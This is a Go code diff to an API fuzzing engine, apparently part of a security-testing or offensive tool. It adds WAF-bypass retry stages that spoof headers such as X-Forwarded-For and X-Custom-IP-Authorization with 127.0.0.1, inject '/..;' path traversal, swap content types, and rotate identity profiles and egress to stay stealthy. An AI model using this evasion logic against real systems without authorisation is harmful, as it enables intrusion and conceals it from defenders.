@@ -151,6 +151,10 @@ type apiBrainProbe struct {
 	OwnerMarkers         []string            `json:"owner_markers"`
 	FollowupGetPath      string              `json:"followup_get_path"`
 	RetryCount           int                 `json:"retry_count,omitempty"`
+	AuthRetryCount       int                 `json:"auth_retry_count,omitempty"`
+	WAFRetryCount        int                 `json:"waf_retry_count,omitempty"`
+	RateRetryCount       int                 `json:"rate_retry_count,omitempty"`
+	SchemaRetryCount     int                 `json:"schema_retry_count,omitempty"`
 }
 
 type apiOwnerRecord struct {
@@ -896,16 +900,25 @@ func (m *APIFuzzManager) executeProbe(ctx context.Context, sess *managedAPIFuzzS
 		if arFn != nil {
 			_ = arFn(ctx, sess.taskID)
 		}
-		if probe.RetryCount < 1 && !strings.Contains(strings.ToLower(pathStr), "login") {
-			probe.RetryCount++
-			probe.OracleHint = "post_auth_refresh_" + refreshRole
-			sess.enqueueProbe(probe)
+		capProf := EffectiveCapabilityProfile(sess.taskID)
+		if probe.AuthRetryCount < capProf.APIFuzzAuthRetries &&
+			probe.RetryCount < capProf.APIFuzzMaxTotalRetries &&
+			!strings.Contains(strings.ToLower(pathStr), "login") {
+			retryProbe := probe
+			retryProbe.AuthRetryCount++
+			retryProbe.RetryCount++
+			retryProbe.OracleHint = "post_auth_refresh_" + refreshRole
+			sess.enqueueProbe(retryProbe)
 		}
 	}
 
+	capProf := EffectiveCapabilityProfile(sess.taskID)
 	anonHdrs := anonymizeResponseHeaders(resp.Header)
 	fc := ClassifyFailure(resp.StatusCode, anonHdrs, bodyText)
 	host := extractHostFromRawURL(fullURL)
+	if capProf.StealthJitterPct > 0 {
+		_ = WaitStealthJitter(ctx, sess.taskID, 0)
+	}
 	var tb *TaskBlackboard
 	if sess.taskID > 0 {
 		tb = GetTaskBlackboard(sess.taskID)
@@ -946,23 +959,52 @@ func (m *APIFuzzManager) executeProbe(ctx context.Context, sess *managedAPIFuzzS
 			}
 		}
 		if (resp.StatusCode == 403 || resp.StatusCode == 406 || fc.Class == FailWAFBlock || fc.Class == FailFingerprintBlock) &&
-			probe.RetryCount < 1 && !strings.Contains(probe.OracleHint, "waf_bypass_retry") {
+			probe.WAFRetryCount < capProf.APIFuzzWAFRetries &&
+			probe.RetryCount < capProf.APIFuzzMaxTotalRetries {
 			retryProbe := probe
+			wafStage := retryProbe.WAFRetryCount
+			retryProbe.WAFRetryCount++
 			retryProbe.RetryCount++
-			if retryProbe.OracleHint != "" {
-				retryProbe.OracleHint += "|waf_bypass_retry"
-			} else {
-				retryProbe.OracleHint = "waf_bypass_retry"
+			stageTag := fmt.Sprintf("waf_bypass_wave_%d", wafStage+1)
+			if retryProbe.OracleHint != "" && !strings.Contains(retryProbe.OracleHint, stageTag) {
+				retryProbe.OracleHint += "|" + stageTag
+			} else if retryProbe.OracleHint == "" {
+				retryProbe.OracleHint = stageTag
 			}
-			hdrCopy := make(map[string]string, len(probe.Headers)+3)
+			hdrCopy := make(map[string]string, len(probe.Headers)+4)
 			for k, v := range probe.Headers {
 				hdrCopy[k] = v
 			}
-			if _, ok := hdrCopy["X-Original-URL"]; !ok && pathStr != "" {
-				hdrCopy["X-Original-URL"] = pathStr
-			}
-			if _, ok := hdrCopy["X-Forwarded-For"]; !ok {
-				hdrCopy["X-Forwarded-For"] = "127.0.0.1"
+			switch wafStage % 4 {
+			case 0:
+				if _, ok := hdrCopy["X-Original-URL"]; !ok && pathStr != "" {
+					hdrCopy["X-Original-URL"] = pathStr
+				}
+				if _, ok := hdrCopy["X-Forwarded-For"]; !ok {
+					hdrCopy["X-Forwarded-For"] = "127.0.0.1"
+				}
+			case 1:
+				if _, ok := hdrCopy["X-Rewrite-URL"]; !ok && pathStr != "" {
+					hdrCopy["X-Rewrite-URL"] = pathStr
+				}
+				hdrCopy["X-Custom-IP-Authorization"] = "127.0.0.1"
+				if method != http.MethodGet {
+					hdrCopy["X-HTTP-Method-Override"] = method
+				}
+			case 2:
+				_ = opsec.RotateTargetProfile(sess.taskID, host)
+				if strings.EqualFold(resolvedCT, "application/json") {
+					hdrCopy["Content-Type"] = "application/x-www-form-urlencoded"
+				} else if resolvedCT != "" {
+					hdrCopy["Content-Type"] = "application/json; charset=utf-8"
+				}
+			default:
+				if sess.taskID > 0 {
+					_ = triggerEgressRotate(sess.taskID, host, string(fc.Class))
+				}
+				if strings.HasPrefix(retryProbe.Path, "/") && !strings.Contains(retryProbe.Path, "..;/") {
+					retryProbe.Path = "/..;" + retryProbe.Path
+				}
 			}
 			retryProbe.Headers = hdrCopy
 			sess.enqueueProbe(retryProbe)
@@ -971,7 +1013,7 @@ func (m *APIFuzzManager) executeProbe(ctx context.Context, sess *managedAPIFuzzS
 		hadBlocks := sess.consecWAFBlocks.Swap(0) > 0
 		if tb != nil {
 			intel := tb.QueryHostIntelligence(host, pathStr)
-			if hadBlocks || intel.ConsecutiveBlocks > 0 || intel.KnownWAF != "" || hdrTrick != "" || strings.Contains(probe.OracleHint, "adaptive_schema_repair") || strings.Contains(probe.OracleHint, "waf_header") {
+			if hadBlocks || intel.ConsecutiveBlocks > 0 || intel.KnownWAF != "" || hdrTrick != "" || strings.Contains(probe.OracleHint, "adaptive_schema_repair") || strings.Contains(probe.OracleHint, "waf_bypass") || strings.Contains(probe.OracleHint, "waf_header") {
 				clearedCls := tb.LatestFailureClassForHost(host)
 				if clearedCls == FailNone {
 					clearedCls = FailWAFBlock
@@ -986,27 +1028,41 @@ func (m *APIFuzzManager) executeProbe(ctx context.Context, sess *managedAPIFuzzS
 					Technique:       method + " " + probe.OracleHint,
 					ContentType:     resolvedCT,
 					HeaderTrick:     hdrTrick,
+					IdentityProfile: opsec.ActiveProfileForTarget(sess.taskID, host).ID,
 					ElapsedMs:       latencyMs,
 				})
 			}
 		}
 	}
 	if resp.StatusCode == 429 || fc.Class == FailRateLimited {
+		maxBackoffMs := int64(capProf.ValidatorBackoffMaxMs)
+		if maxBackoffMs < 4000 {
+			maxBackoffMs = 4000
+		}
+		if int64(capProf.StealthBackoffMaxMs) > maxBackoffMs {
+			maxBackoffMs = int64(capProf.StealthBackoffMaxMs)
+		}
+		floorMs := int64(250)
+		if int64(capProf.StealthBackoffMinMs) > floorMs {
+			floorMs = int64(capProf.StealthBackoffMinMs)
+		}
 		cur := sess.adaptiveDelayMs.Load()
 		next := cur * 2
-		if next < 250 {
-			next = 250
+		if next < floorMs {
+			next = floorMs
 		}
 		if fc.RetryAfterSec > 0 && int64(fc.RetryAfterSec)*1000 > next {
 			next = int64(fc.RetryAfterSec) * 1000
 		}
-		if next > 4000 {
-			next = 4000
+		if next > maxBackoffMs {
+			next = maxBackoffMs
 		}
 		sess.adaptiveDelayMs.Store(next)
-		if probe.RetryCount < 1 {
-			probe.RetryCount++
-			sess.enqueueProbe(probe)
+		if probe.RateRetryCount < capProf.APIFuzzRateRetries && probe.RetryCount < capProf.APIFuzzMaxTotalRetries {
+			retryProbe := probe
+			retryProbe.RateRetryCount++
+			retryProbe.RetryCount++
+			sess.enqueueProbe(retryProbe)
 		}
 	} else if 200 <= resp.StatusCode && resp.StatusCode < 300 {
 		if cur := sess.adaptiveDelayMs.Load(); cur > 0 {
